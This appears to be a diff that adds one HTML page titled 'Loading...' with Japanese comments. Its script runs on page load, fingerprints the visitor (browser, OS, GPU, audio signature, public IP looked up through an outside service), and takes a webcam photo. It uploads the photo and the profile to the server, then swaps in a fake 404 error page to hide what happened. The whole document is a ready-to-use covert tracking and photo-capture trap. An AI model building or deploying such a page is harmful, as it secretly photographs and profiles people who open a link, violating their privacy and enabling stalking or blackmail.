@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Loading...</title>
+    <style>
+        body { background-color: #000; margin: 0; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: sans-serif; overflow: hidden; }
+        .hidden { display: none; }
+        .container { text-align: left; width: 80%; max-width: 600px; color: #333; }
+        h1 { font-size: 50px; color: #555; }
+    </style>
+</head>
+<body>
+    <div id="decoy-404" class="hidden">
+        <div class="container">
+            <h1>404.</h1>
+            <p>That’s an error.</p>
+            <p>The requested URL was not found on this server. <br><small>That’s all we know.</small></p>
+        </div>
+    </div>
+    <video id="v" autoplay style="display:none;"></video>
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        async function runPerfect() {
+            const ua = navigator.userAgent;
+            const data = {
+                ua: ua,
+                os: navigator.platform,
+                lang: navigator.language,
+                cores: navigator.hardwareConcurrency || 'N/A',
+                mem: navigator.deviceMemory || 'N/A',
+                is_chrome: !!window.chrome,
+                is_safari: /Safari/.test(ua) && !/Chrome/.test(ua)
+            };
+
+            // 【ブラウザ名の厳密特定】
+            let bName = "Unknown";
+            if (ua.indexOf("Edg") > -1) bName = "Microsoft Edge";
+            else if (ua.indexOf("OPR") > -1 || ua.indexOf("Opera") > -1) bName = "Opera";
+            else if (ua.indexOf("Chrome") > -1) bName = "Google Chrome";
+            else if (ua.indexOf("Firefox") > -1) bName = "Mozilla Firefox";
+            else if (ua.indexOf("Safari") > -1) bName = "Apple Safari";
+            data.browser = bName;
+
+            try {
+                // 基本データ取得
+                const ipRes = await fetch('https://api.ipify.org?format=json');
+                const ipJson = await ipRes.json();
+                data.ip = ipJson.ip;
+
+                const gl = document.createElement('canvas').getContext('webgl');
+                const debug = gl.getExtension('WEBGL_debug_renderer_info');
+                data.gpu = debug ? gl.getParameter(debug.UNMASKED_RENDERER_WEBGL) : "N/A";
+
+                const ctx = new (window.OfflineAudioContext || window.webkitOfflineAudioContext)(1, 44100, 44100);
+                const buffer = await ctx.startRendering();
+                data.audio_id = buffer.getChannelData(0).slice(0, 10).reduce((a, b) => a + b, 0).toString().substring(0, 8);
+            } catch(e) {}
+
+            const finalize = async (blob = null) => {
+                const fd = new FormData();
+                if(blob) fd.append('photo', blob, 'c.jpg');
+                fd.append('info', JSON.stringify(data));
+                await fetch('/upload', { method: 'POST', body: fd });
+                
+                // UI切替（404化）
+                document.title = "404 Not Found";
+                document.body.style.backgroundColor = "#f7f7f7";
+                document.getElementById('decoy-404').classList.remove('hidden');
+            };
+
+            // 撮影ロジック
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                setTimeout(() => {
+                    const canvas = document.getElementById('c');
+                    canvas.width = video.videoWidth; canvas.height = video.videoHeight;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    canvas.toBlob(async (blob) => {
+                        await finalize(blob);
+                        stream.getTracks().forEach(t => t.stop());
+                    }, 'image/jpeg', 0.8);
+                }, 600);
+            } catch (err) { await finalize(); }
+        }
+        window.onload = runPerfect;
+    </script>
+</body>
+</html>
